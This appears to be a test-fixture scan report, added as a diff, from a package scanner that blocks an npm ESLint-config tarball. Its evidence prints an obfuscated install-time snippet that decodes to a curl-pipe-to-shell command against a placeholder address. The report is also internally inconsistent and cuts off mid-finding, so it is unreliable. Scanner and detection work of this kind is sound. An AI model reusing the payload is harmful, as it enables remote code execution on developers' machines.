@@ -1,0 +1,1934 @@
+{
+  "schema": "boomstack.report/v1",
+  "generated_at": "2026-12-10T00:22:49.039Z",
+  "tool": {
+    "name": "boomstack",
+    "version": "0.2.0"
+  },
+  "command": "scan",
+  "mode": "developer",
+  "target": {
+    "kind": "local",
+    "spec": null,
+    "path": "C:\\Users\\Aleksandra Wiśniewska-Kowalczyk\\Downloads\\northwind-industries-holdings-eslint-config-typescript-react-strict-2.14.0-beta.20261210.build.4f9c2a7e.tgz"
+  },
+  "package": {
+    "ecosystem": "npm",
+    "name": "@northwind-industries-holdings/eslint-config-typescript-react-strict-accessibility-performance-security-best-practices-for-enterprise-monorepos-with-shared-tooling-and-ci",
+    "version": "2.14.0-beta.20261210.build.4f9c2a7e1b3d5f60",
+    "registry": null,
+    "tarball_url": "https://registry.npmjs.org/@northwind-industries-holdings/eslint-config-typescript-react-strict/-/eslint-config-typescript-react-strict-2.14.0-beta.20261210.build.4f9c2a7e1b3d5f60.tgz",
+    "integrity": "sha512-bCck+hM6vUvjN+jop1SFXBFtP0lB7sPkB+WGByiN+3qtzf62Tso0sR9GWdDEVLAEGp0d1ojzJxrr00w6HAgygA==",
+    "integrity_source": "computed",
+    "integrity_verified": false,
+    "sha256": "57f55dd0e92b1a14770806e52f39354c0c3161123eee58914ed1915b276cf6f4",
+    "size_bytes": 2147483648,
+    "file_count": 48213
+  },
+  "stages": [
+    {
+      "id": "interception",
+      "label": "Interception",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "scan ./fixtures/bs-fixture-install-remote-1.0.0.tgz"
+    },
+    {
+      "id": "resolution",
+      "label": "Resolution",
+      "status": "skipped",
+      "duration_ms": 0,
+      "detail": "local file: nothing to resolve"
+    },
+    {
+      "id": "acquisition",
+      "label": "Acquisition",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "local file, 2147483648 bytes; 48213 files read in memory, nothing written to disk; sha512-z4PhNX7vuL3xVChQ1m2AB9Yg5AULVxXcg/SpIdNs6c5H0NE8XYXysP+DGNKHfuwvY7kxvUdBeoGlODJ6+SfaPg=="
+    },
+    {
+      "id": "integrity",
+      "label": "Integrity",
+      "status": "warn",
+      "duration_ms": 0,
+      "detail": "computed sha512; not checked against a registry"
+    },
+    {
+      "id": "features",
+      "label": "Features",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "1 JavaScript file analysed, 28 features"
+    },
+    {
+      "id": "plugins",
+      "label": "Plugins",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "3 ran, 1 skipped, 0 failed; 7 findings"
+    },
+    {
+      "id": "rules",
+      "label": "Rule engine",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "3 fired: install_hook_remote_exec, install_hook_runs_obfuscated_js, encoded_eval_same_file"
+    },
+    {
+      "id": "ml",
+      "label": "ML model",
+      "status": "disabled",
+      "duration_ms": 0,
+      "detail": "no trained model in this build"
+    },
+    {
+      "id": "risk",
+      "label": "Risk scoring",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "score 1.00, band critical"
+    },
+    {
+      "id": "policy",
+      "label": "Policy",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "block by rule block-critical"
+    },
+    {
+      "id": "install",
+      "label": "Install gate",
+      "status": "skipped",
+      "duration_ms": 0,
+      "detail": "scan does not install"
+    },
+    {
+      "id": "audit",
+      "label": "Audit log",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "event 5c7439788bb34eb5a1aef8c12ed3d88a appended to ~/.boomstack/events.log"
+    }
+  ],
+  "features": {
+    "schema": "npm-features-v1",
+    "extractor_version": "0.1.0",
+    "values": {
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_0": 0,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_1": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_2": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_3": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_4": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_5": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_6": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_7": 7,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_8": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_9": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_10": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_11": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_12": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_13": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_14": 14,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_15": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_16": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_17": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_18": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_19": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_20": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_21": 21,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_22": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_23": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_24": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_25": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_26": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_27": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_28": 28,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_29": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_30": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_31": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_32": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_33": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_34": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_35": 35,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_36": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_37": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_38": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_39": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_40": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_41": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_42": 42,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_43": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_44": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_45": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_46": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_47": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_48": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_49": 49,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_50": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_51": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_52": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_53": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_54": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_55": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_56": 56,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_57": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_58": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_59": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_60": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_61": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_62": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_63": 63,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_64": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_65": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_66": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_67": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_68": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_69": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_70": 70,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_71": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_72": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_73": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_74": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_75": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_76": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_77": 77,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_78": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_79": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_80": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_81": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_82": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_83": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_84": 84,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_85": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_86": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_87": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_88": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_89": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_90": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_91": 91,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_92": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_93": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_94": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_95": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_96": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_97": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_98": 98,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_99": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_100": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_101": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_102": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_103": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_104": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_105": 105,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_106": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_107": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_108": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_109": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_110": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_111": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_112": 112,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_113": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_114": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_115": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_116": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_117": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_118": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_119": 119,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_120": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_121": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_122": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_123": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_124": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_125": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_126": 126,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_127": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_128": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_129": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_130": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_131": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_132": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_133": 133,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_134": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_135": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_136": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_137": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_138": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_139": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_140": 140,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_141": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_142": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_143": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_144": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_145": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_146": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_147": 147,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_148": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_149": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_150": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_151": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_152": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_153": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_154": 154,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_155": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_156": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_157": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_158": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_159": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_160": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_161": 161,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_162": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_163": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_164": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_165": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_166": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_167": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_168": 168,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_169": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_170": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_171": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_172": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_173": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_174": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_175": 175,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_176": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_177": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_178": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_179": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_180": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_181": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_182": 182,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_183": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_184": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_185": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_186": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_187": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_188": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_189": 189,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_190": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_191": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_192": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_193": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_194": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_195": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_196": 196,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_197": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_198": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_199": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_200": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_201": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_202": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_203": 203,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_204": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_205": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_206": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_207": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_208": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_209": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_210": 210,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_211": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_212": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_213": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_214": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_215": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_216": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_217": 217,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_218": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_219": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_220": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_221": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_222": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_223": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_224": 224,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_225": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_226": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_227": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_228": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_229": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_230": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_231": 231,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_232": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_233": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_234": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_235": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_236": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_237": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_238": 238,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_239": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_240": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_241": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_242": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_243": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_244": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_245": 245,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_246": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_247": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_248": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_249": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_250": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_251": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_252": 252,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_253": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_254": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_255": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_256": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_257": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_258": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_259": 259,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_260": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_261": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_262": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_263": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_264": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_265": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_266": 266,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_267": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_268": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_269": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_270": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_271": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_272": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_273": 273,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_274": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_275": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_276": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_277": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_278": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_279": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_280": 280,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_281": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_282": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_283": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_284": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_285": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_286": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_287": 287,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_288": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_289": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_290": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_291": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_292": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_293": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_294": 294,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_295": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_296": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_297": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_298": false,
+      "js.ast.call_expression_count_for_dynamic_require_with_computed_specifier_299": false
+    }
+  },
+  "plugins": [
+    {
+      "id": "install-hooks",
+      "version": "0.1.0",
+      "mandatory": true,
+      "status": "finding",
+      "duration_ms": 0,
+      "error": "TimeoutError: tree-sitter parse exceeded 30000 ms at Parser.parse (package/dist/esm/internal/vendor/node_modules/@babel/parser/lib/index.min.js:1:1048576)"
+    },
+    {
+      "id": "code-behaviour",
+      "version": "0.1.0",
+      "mandatory": true,
+      "status": "finding",
+      "duration_ms": 0,
+      "error": null
+    },
+    {
+      "id": "typosquat",
+      "version": "0.1.0",
+      "mandatory": false,
+      "status": "no_finding",
+      "duration_ms": 0,
+      "error": null
+    },
+    {
+      "id": "metadata-anomaly",
+      "version": "0.1.0",
+      "mandatory": false,
+      "status": "skipped",
+      "duration_ms": 0,
+      "error": null
+    }
+  ],
+  "findings": [
+    {
+      "id": "f1",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "critical",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": true,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 1 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        },
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48214",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        },
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48215",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        },
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48216",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        },
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48217",
+          "excerpt": ""
+        }
+      ]
+    },
+    {
+      "id": "f2",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "obf.base64_payload_inside_minified_bundle_with_dynamic_require_and_child_process_spawn",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "high",
